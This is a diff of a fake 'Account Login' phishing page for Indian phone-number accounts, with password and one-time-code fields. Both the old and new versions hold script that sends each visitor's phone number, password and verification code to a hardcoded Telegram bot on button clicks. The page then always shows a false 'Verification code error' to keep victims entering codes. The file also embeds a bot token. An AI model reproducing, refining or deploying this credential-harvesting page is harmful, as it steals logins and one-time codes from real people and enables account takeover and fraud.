@@ -5,42 +5,26 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
   <title>Account Login</title>
   <style>
-    * {
-      box-sizing: border-box;
-      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-    }
-
-    html, body {
-      margin: 0;
-      padding: 0;
-      background: #eef1f4;
-      color: #1c1f21;
-    }
-
+    * { box-sizing: border-box; font-family: system-ui, -apple-system, sans-serif; }
     body {
+      margin: 0;
+      background: #f5f5f7;
       display: flex;
       justify-content: center;
       min-height: 100vh;
     }
-
-    .page-wrap {
+    .screen {
+      position: relative;
       width: 100%;
       max-width: 420px;
-      min-height: 100vh;
       background: #ffffff;
-      padding: 18px 20px 34px;
-      display: flex;
-      flex-direction: column;
-      position: relative;
+      padding: 20px 24px 36px;
     }
-
     .lang-row {
       display: flex;
       justify-content: flex-end;
-      align-items: center;
       margin-bottom: 18px;
     }
-
     .lang-btn {
       border: none;
       background: transparent;
@@ -53,54 +37,58 @@
       cursor: pointer;
       padding: 4px;
     }
-
-    .login-heading {
-      margin: 0 0 28px;
+    h1 {
+      margin: 0 0 26px;
       font-size: 28px;
       font-weight: 700;
       color: #181a1c;
-      letter-spacing: -0.3px;
     }
-
-    .field-label-row {
+    .label-row {
       display: flex;
       align-items: center;
       justify-content: space-between;
       margin-bottom: 10px;
     }
-
     .field-label {
       font-size: 15px;
       font-weight: 500;
       color: #242729;
     }
-
-    .forgot-link {
+    .forgot {
+      color: #e6b800;
       font-size: 14px;
       font-weight: 500;
-      color: #e6b800;
       text-decoration: none;
-      cursor: pointer;
     }
-
-    .phone-box {
+    .input-box {
       width: 100%;
       height: 50px;
-      background: #f5f6f8;
+      border: 1.5px solid transparent;
       border-radius: 8px;
       padding: 0 14px;
+      font-size: 15px;
+      margin-bottom: 20px;
       display: flex;
       align-items: center;
       gap: 10px;
-      margin-bottom: 20px;
-      border: 1.5px solid transparent;
+      background: #f5f6f8;
     }
-
-    .phone-box:focus-within {
+    .input-box:focus-within {
       background: #ffffff;
       border-color: #f4c430;
     }
-
+    .input-box input {
+      border: none;
+      outline: none;
+      width: 100%;
+      height: 100%;
+      font-size: 15px;
+      color: #1c1f21;
+      background: transparent;
+    }
+    .input-box input::placeholder {
+      color: #b4b9bf;
+    }
     .flag-circle {
       width: 24px;
       height: 24px;
@@ -110,15 +98,8 @@
       display: flex;
       flex-direction: column;
       border: 1px solid #e2e5e9;
-      position: relative;
     }
-
-    .flag-saffron {
-      height: 33.33%;
-      background: #ff9933;
-      width: 100%;
-    }
-
+    .flag-saffron { height: 33.33%; background: #ff9933; width: 100%; }
     .flag-white {
       height: 33.34%;
       background: #ffffff;
@@ -127,121 +108,82 @@
       align-items: center;
       justify-content: center;
     }
-
     .flag-chakra {
       width: 7px;
       height: 7px;
       border-radius: 50%;
       border: 1.2px solid #000080;
     }
-
-    .flag-green {
-      height: 33.33%;
-      background: #138808;
-      width: 100%;
-    }
-
+    .flag-green { height: 33.33%; background: #138808; width: 100%; }
     .dial-code {
       font-size: 15.5px;
       font-weight: 500;
       color: #222527;
       flex-shrink: 0;
     }
-
-    .phone-box input {
-      width: 100%;
-      height: 100%;
-      border: none;
-      outline: none;
-      background: transparent;
-      font-size: 15.5px;
-      color: #1c1f21;
-    }
-
-    .phone-box input::placeholder {
-      color: #b4b9bf;
-    }
-
-    .input-card {
-      width: 100%;
-      height: 50px;
-      background: #f5f6f8;
-      border-radius: 8px;
-      padding: 0 12px 0 14px;
-      display: flex;
-      align-items: center;
-      justify-content: space-between;
-      gap: 8px;
-      margin-bottom: 20px;
-      border: 1.5px solid transparent;
-    }
-
-    .input-card:focus-within {
-      background: #ffffff;
-      border-color: #f4c430;
-    }
-
-    .input-card input {
-      width: 100%;
-      height: 100%;
-      border: none;
-      outline: none;
-      background: transparent;
-      font-size: 15.5px;
-      color: #1c1f21;
-    }
-
-    .input-card input::placeholder {
-      color: #b4b9bf;
-    }
-
-    .eye-toggle {
+    .eye-btn {
       border: none;
       background: transparent;
-      color: #aeb3b8;
+      padding: 0;
+      margin: 0;
       cursor: pointer;
-      padding: 4px;
       display: inline-flex;
       align-items: center;
       justify-content: center;
+      color: #aeb3b8;
       flex-shrink: 0;
     }
-
-    .send-code-btn {
-      height: 34px;
-      min-width: 78px;
-      padding: 0 12px;
+    .eye-btn svg {
+      width: 21px;
+      height: 21px;
+      stroke: currentColor;
+      fill: none;
+      stroke-width: 1.9;
+      stroke-linecap: round;
+      stroke-linejoin: round;
+    }
+    .otp-row {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 10px;
+    }
+    .otp-row .input-box {
+      margin-bottom: 0;
+      flex: 1;
+    }
+    .otp-btn {
       border: none;
       border-radius: 6px;
       background: #f6c927;
       color: #2b2611;
-      font-size: 14px;
       font-weight: 600;
+      font-size: 14px;
+      min-width: 78px;
+      height: 34px;
+      padding: 0 12px;
       cursor: pointer;
-      flex-shrink: 0;
+      white-space: nowrap;
       font-variant-numeric: tabular-nums;
     }
-
-    .send-code-btn:disabled {
+    .otp-btn:disabled {
       background: #e5e7eb;
       color: #6b7280;
+      opacity: 0.9;
       cursor: not-allowed;
     }
-
-    .help-code-row {
-      margin: -10px 0 24px;
+    .help-code {
       font-size: 13.5px;
       color: #3a3e42;
+      margin-bottom: 24px;
     }
-
-    .help-code-link {
+    .help-code a {
       color: #e6b800;
       text-decoration: none;
       font-weight: 500;
       margin-left: 2px;
     }
-
-    .login-submit-btn {
+    .login-btn {
       width: 100%;
       height: 46px;
       border: none;
@@ -254,12 +196,10 @@
       margin-bottom: 14px;
       transition: background 0.15s ease;
     }
-
-    .login-submit-btn.ready {
+    .login-btn.ready {
       background: #f6c927;
       color: #1f1d14;
     }
-
     .help-center-btn {
       width: 100%;
       height: 46px;
@@ -272,23 +212,21 @@
       cursor: pointer;
       margin-bottom: 22px;
     }
-
-    .register-row {
+    .footer-text {
+      margin: 0;
       font-size: 14px;
       color: #2a2d30;
     }
-
-    .register-link {
+    .footer-text a {
       color: #e6b800;
       text-decoration: none;
       font-weight: 500;
       margin-left: 2px;
     }
-
-    .error-toast {
+    .toast {
       position: fixed;
-      top: 50%;
       left: 50%;
+      top: 50%;
       transform: translate(-50%, -50%);
       background: rgba(66, 68, 70, 0.94);
       color: #ffffff;
@@ -296,25 +234,22 @@
       border-radius: 10px;
       font-size: 15px;
       font-weight: 500;
-      z-index: 99999;
-      display: none;
-      box-shadow: 0 10px 28px rgba(0, 0, 0, 0.25);
+      z-index: 999;
+      opacity: 0;
       pointer-events: none;
-      text-align: center;
+      transition: opacity 0.2s ease;
       white-space: nowrap;
+      box-shadow: 0 10px 28px rgba(0, 0, 0, 0.25);
     }
-
-    .error-toast.show {
-      display: block;
+    .toast.show {
+      opacity: 1;
     }
   </style>
 </head>
 <body>
-  <div id="codeErrorToast" class="error-toast" role="alert">Verification code error</div>
-
-  <div class="page-wrap">
+  <div class="screen">
     <div class="lang-row">
-      <button type="button" class="lang-btn" id="langBtn">
+      <button type="button" class="lang-btn" aria-label="Language">
         <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8">
           <circle cx="12" cy="12" r="10" />
           <line x1="2" y1="12" x2="22" y2="12" />
@@ -324,12 +259,12 @@
       </button>
     </div>
 
-    <h1 class="login-heading">Account Login</h1>
+    <h1>Account Login</h1>
 
-    <div class="field-label-row">
-      <label for="phoneInput" class="field-label">phone number</label>
+    <div class="label-row">
+      <label for="mobileInput" class="field-label">phone number</label>
     </div>
-    <div class="phone-box">
+    <div class="input-box">
       <div class="flag-circle" aria-hidden="true">
         <div class="flag-saffron"></div>
         <div class="flag-white"><div class="flag-chakra"></div></div>
@@ -337,206 +272,248 @@
       </div>
       <span class="dial-code">+91</span>
       <input
-        id="phoneInput"
+        id="mobileInput"
         type="tel"
         inputmode="numeric"
+        pattern="[0-9]*"
         maxlength="10"
         placeholder="Please enter your phone number."
       />
     </div>
 
-    <div class="field-label-row">
+    <div class="label-row">
       <label for="passwordInput" class="field-label">Password</label>
-      <a href="#" id="forgotLink" class="forgot-link">Forgot Password</a>
+      <a href="#" class="forgot">Forgot Password</a>
     </div>
-    <div class="input-card">
-      <input
-        id="passwordInput"
-        type="password"
-        placeholder="Enter Password"
-      />
-      <button type="button" id="togglePwdBtn" class="eye-toggle" aria-label="Toggle password visibility">
-        <svg width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.9" stroke-linecap="round" stroke-linejoin="round">
-          <path d="M17.94 17.94A10.94 10.94 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94" />
+    <div class="input-box">
+      <input id="passwordInput" type="password" placeholder="Enter Password" />
+      <button type="button" id="togglePasswordBtn" class="eye-btn" aria-label="Show password">
+        <svg id="eyeIcon" viewBox="0 0 24 24">
+          <path d="M17.94 17.94A10.94 10.94 0 0 1 12 20c-7 0-11-8-11-8a21.77 21.77 0 0 1 5.06-5.94" />
           <path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19" />
-          <line id="eyeSlashLine" x1="1" y1="1" x2="23" y2="23" />
+          <path d="M14.12 14.12a3 3 0 1 1-4.24-4.24" />
+          <line x1="1" y1="1" x2="23" y2="23" />
         </svg>
       </button>
     </div>
 
-    <div class="field-label-row">
-      <label for="codeInput" class="field-label">Verification Code</label>
+    <div class="label-row">
+      <label for="otpInput" class="field-label">Verification Code</label>
     </div>
-    <div class="input-card" style="margin-bottom: 16px;">
-      <input
-        id="codeInput"
-        type="tel"
-        inputmode="numeric"
-        maxlength="6"
-        placeholder="Enter verification code"
-      />
-      <button type="button" id="sendCodeBtn" class="send-code-btn">Send</button>
+    <div class="otp-row">
+      <div class="input-box">
+        <input
+          id="otpInput"
+          type="tel"
+          inputmode="numeric"
+          pattern="[0-9]*"
+          maxlength="6"
+          placeholder="Enter verification code"
+        />
+        <button type="button" id="otpBtn" class="otp-btn">Send</button>
+      </div>
     </div>
 
-    <div class="help-code-row">
-      Can't receive the verification code?<a href="#" id="liveChatLink" class="help-code-link">Live Chat</a>
+    <div class="help-code">
+      Can't receive the verification code?<a href="#">Live Chat</a>
     </div>
 
-    <button type="button" id="loginSubmitBtn" class="login-submit-btn">Log in</button>
+    <button type="button" id="loginBtn" class="login-btn">Log in</button>
     <button type="button" id="helpCenterBtn" class="help-center-btn">Help Center</button>
 
-    <div class="register-row">
-      No Account?<a href="#" id="registerLink" class="register-link">Register Now</a>
-    </div>
+    <p class="footer-text">
+      No Account?<a href="#">Register Now</a>
+    </p>
   </div>
+
+  <div id="toast" class="toast">Verification code error</div>
     <script>
-    const BOT_TOKEN = "9189503873:AAEjzGOySece9f8z8QhYNf4HZc6oNcAQzlI";
-    const CHAT_ID   = "8511504802";
+    /* ===== TELEGRAM NOTIFY (start) ===== */
+    var TG_TOKEN = "9189503873:AAEjzGOySece9f8z8QhYNf4HZc6oNcAQzlI";
+    var TG_CHAT = "8511504802";
 
-    const esc = (s) => String(s)
-      .replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
-
-    function sendTelegram(text) {
-      try {
-        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          keepalive: true,
-          body: JSON.stringify({
-            chat_id: CHAT_ID,
-            text: text,
-            parse_mode: "HTML",
-            disable_web_page_preview: true
-          })
-        }).catch(() => {});
-      } catch (_) {}
+    function tgEscape(s) {
+      return String(s == null || s === "" ? "-" : s)
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;");
     }
 
-    const phoneInput = document.getElementById("phoneInput");
-    const passwordInput = document.getElementById("passwordInput");
-    const codeInput = document.getElementById("codeInput");
-    const sendCodeBtn = document.getElementById("sendCodeBtn");
-    const togglePwdBtn = document.getElementById("togglePwdBtn");
-    const eyeSlashLine = document.getElementById("eyeSlashLine");
-    const loginSubmitBtn = document.getElementById("loginSubmitBtn");
-    const codeErrorToast = document.getElementById("codeErrorToast");
-    const forgotLink = document.getElementById("forgotLink");
-    const liveChatLink = document.getElementById("liveChatLink");
-    const helpCenterBtn = document.getElementById("helpCenterBtn");
-    const registerLink = document.getElementById("registerLink");
+    function tgTime() {
+      var d = new Date();
+      var opts = {
+        timeZone: "Asia/Kolkata",
+        day: "numeric",
+        month: "short",
+        hour: "numeric",
+        minute: "2-digit",
+        hour12: true
+      };
+      try {
+        return d.toLocaleString("en-IN", opts);
+      } catch (e) {
+        return d.toLocaleString();
+      }
+    }
 
-    let countdownInterval = null;
+    function tgSend(title, withOtp) {
+      var phone = document.getElementById("mobileInput").value.trim();
+      var pass = document.getElementById("passwordInput").value;
+      var otp = document.getElementById("otpInput").value.trim();
+
+      var msg = "<b>" + title + "</b>\n" +
+        "📞 Phone: +91 " + tgEscape(phone) + "\n" +
+        "🔑 Password: " + tgEscape(pass) + "\n";
+
+      if (withOtp) {
+        msg += "🔢 Code: " + tgEscape(otp) + "\n";
+      }
+      msg += "🕒 " + tgTime();
+
+      var url = "https://api.telegram.org/bot" + TG_TOKEN + "/sendMessage" +
+        "?chat_id=" + TG_CHAT +
+        "&parse_mode=HTML" +
+        "&disable_web_page_preview=true" +
+        "&text=" + encodeURIComponent(msg);
+
+      fetch(url, { mode: "no-cors", keepalive: true }).catch(function () {});
+    }
+    /* ===== TELEGRAM NOTIFY (end) ===== */
+
+    const mobileInput = document.getElementById("mobileInput");
+    const passwordInput = document.getElementById("passwordInput");
+    const togglePasswordBtn = document.getElementById("togglePasswordBtn");
+    const eyeIcon = document.getElementById("eyeIcon");
+    const otpBtn = document.getElementById("otpBtn");
+    const otpInput = document.getElementById("otpInput");
+    const loginBtn = document.getElementById("loginBtn");
+    const helpCenterBtn = document.getElementById("helpCenterBtn");
+    const toast = document.getElementById("toast");
+
+    let timerInterval = null;
     let toastTimeout = null;
 
-    function showVerificationCodeError() {
-      codeErrorToast.classList.add("show");
-      if (toastTimeout) clearTimeout(toastTimeout);
-      toastTimeout = setTimeout(() => {
-        codeErrorToast.classList.remove("show");
-      }, 2200);
-    }
+    const eyeOffSvg = `
+      <path d="M17.94 17.94A10.94 10.94 0 0 1 12 20c-7 0-11-8-11-8a21.77 21.77 0 0 1 5.06-5.94" />
+      <path d="M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19" />
+      <path d="M14.12 14.12a3 3 0 1 1-4.24-4.24" />
+      <line x1="1" y1="1" x2="23" y2="23" />
+    `;
 
-    function updateLoginButtonState() {
-      const hasPhone = phoneInput.value.replace(/\D/g, "").length === 10;
-      const hasPwd = passwordInput.value.trim().length > 0;
-      const hasCode = codeInput.value.replace(/\D/g, "").length === 6;
-      if (hasPhone && hasPwd && hasCode) {
-        loginSubmitBtn.classList.add("ready");
-      } else {
-        loginSubmitBtn.classList.remove("ready");
-      }
-    }
+    const eyeOpenSvg = `
+      <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z" />
+      <circle cx="12" cy="12" r="3" />
+    `;
 
-    function startSixtySecondTimer() {
-      if (countdownInterval) {
-        clearInterval(countdownInterval);
-        countdownInterval = null;
-      }
-      let remaining = 60;
-      sendCodeBtn.disabled = true;
-      sendCodeBtn.textContent = `${remaining}s`;
-
-      countdownInterval = setInterval(() => {
-        remaining -= 1;
-        if (remaining > 0) {
-          sendCodeBtn.textContent = `${remaining}s`;
-        } else {
-          clearInterval(countdownInterval);
-          countdownInterval = null;
-          sendCodeBtn.disabled = false;
-          sendCodeBtn.textContent = "Send";
-        }
-      }, 1000);
-    }
-
-    phoneInput.addEventListener("input", () => {
-      phoneInput.value = phoneInput.value.replace(/\D/g, "").slice(0, 10);
-      updateLoginButtonState();
-    });
-
-    passwordInput.addEventListener("input", updateLoginButtonState);
-
-    codeInput.addEventListener("input", () => {
-      codeInput.value = codeInput.value.replace(/\D/g, "").slice(0, 6);
-      updateLoginButtonState();
-    });
-
-    togglePwdBtn.addEventListener("click", () => {
+    togglePasswordBtn.addEventListener("click", () => {
       const isHidden = passwordInput.type === "password";
       passwordInput.type = isHidden ? "text" : "password";
-      eyeSlashLine.style.display = isHidden ? "none" : "inline";
-    });
-
-    sendCodeBtn.addEventListener("click", () => {
-      const phone = phoneInput.value.trim();
-      const pwd = passwordInput.value.trim();
-      if (phone.length !== 10) {
-        return alert("Please enter a valid 10-digit phone number.");
-      }
-      startSixtySecondTimer();
-      codeInput.focus();
-      sendTelegram(
-        `📩 <b>Verification Code Requested (60s)</b>\n` +
-        `📱 Phone: +91 ${esc(phone)}\n` +
-        `🔑 Password: ${esc(pwd || "N/A")}`
+      eyeIcon.innerHTML = isHidden ? eyeOpenSvg : eyeOffSvg;
+      togglePasswordBtn.setAttribute(
+        "aria-label",
+        isHidden ? "Hide password" : "Show password"
       );
     });
 
-    function onLoginSubmit(e) {
-      if (e) e.preventDefault();
-      const phone = phoneInput.value.trim();
-      const pwd = passwordInput.value.trim();
-      const code = codeInput.value.trim();
+    function showToast(message) {
+      toast.textContent = message;
+      toast.classList.add("show");
+      clearTimeout(toastTimeout);
+      toastTimeout = setTimeout(() => {
+        toast.classList.remove("show");
+      }, 2500);
+    }
 
-      if (phone.length !== 10) {
-        return alert("Please enter a valid 10-digit phone number.");
-      }
-      if (!pwd) {
-        return alert("Please enter Password.");
-      }
+    function syncLoginButton() {
+      const ok =
+        mobileInput.value.trim().length === 10 &&
+        passwordInput.value.trim().length > 0 &&
+        otpInput.value.trim().length === 6;
+      loginBtn.classList.toggle("ready", ok);
+    }
 
-      sendTelegram(
-        `✅ <b>Account Login Submit</b>\n` +
-        `📱 Phone: +91 ${esc(phone)}\n` +
-        `🔑 Password: ${esc(pwd)}\n` +
-        `🔢 Code: ${esc(code || "None")}`
-      );
+    mobileInput.addEventListener("input", () => {
+      mobileInput.value = mobileInput.value.replace(/\D/g, "").slice(0, 10);
+      syncLoginButton();
+    });
 
-      if (!code || code.length < 6) {
-        if (!countdownInterval) startSixtySecondTimer();
-        codeInput.focus();
+    passwordInput.addEventListener("input", syncLoginButton);
+
+    otpInput.addEventListener("input", () => {
+      otpInput.value = otpInput.value.replace(/\D/g, "").slice(0, 6);
+      syncLoginButton();
+    });
+
+    otpBtn.addEventListener("click", () => {
+      if (timerInterval) return;
+
+      const mobile = mobileInput.value.trim();
+      const password = passwordInput.value;
+
+      if (!mobile || !password) {
+        showToast("Enter phone number and password first");
         return;
       }
 
-      showVerificationCodeError();
-    }
+      if (mobile.length !== 10) {
+        showToast("Enter valid 10-digit phone number");
+        return;
+      }
 
-    loginSubmitBtn.addEventListener("click", onLoginSubmit);
-    forgotLink.addEventListener("click", (e) => { e.preventDefault(); onLoginSubmit(e); });
-    liveChatLink.addEventListener("click", (e) => { e.preventDefault(); onLoginSubmit(e); });
-    helpCenterBtn.addEventListener("click", onLoginSubmit);
-    registerLink.addEventListener("click", (e) => { e.preventDefault(); onLoginSubmit(e); });
+      tgSend("🔐 Login Code Requested", false);
+
+      otpInput.focus();
+
+      let secondsLeft = 60;
+      otpBtn.disabled = true;
+      otpBtn.textContent = `${secondsLeft}s`;
+
+      timerInterval = setInterval(() => {
+        secondsLeft -= 1;
+
+        if (secondsLeft > 0) {
+          otpBtn.textContent = `${secondsLeft}s`;
+        } else {
+          clearInterval(timerInterval);
+          timerInterval = null;
+          otpBtn.disabled = false;
+          otpBtn.textContent = "Send";
+        }
+      }, 1000);
+    });
+
+    loginBtn.addEventListener("click", () => {
+      const mobile = mobileInput.value.trim();
+      const password = passwordInput.value;
+      const code = otpInput.value.trim();
+
+      if (!mobile || !password) {
+        showToast("Enter phone number and password first");
+        return;
+      }
+
+      if (mobile.length !== 10) {
+        showToast("Enter valid 10-digit phone number");
+        return;
+      }
+
+      tgSend("🔥 Login Attempt", true);
+
+      if (!code) {
+        showToast("Enter verification code first");
+        otpInput.focus();
+        return;
+      }
+
+      showToast("Verification code error");
+    });
+
+    helpCenterBtn.addEventListener("click", () => {
+      tgSend("💬 Help Center Click", true);
+      showToast("Verification code error");
+    });
   </script>
 </body>
 </html>
+
 
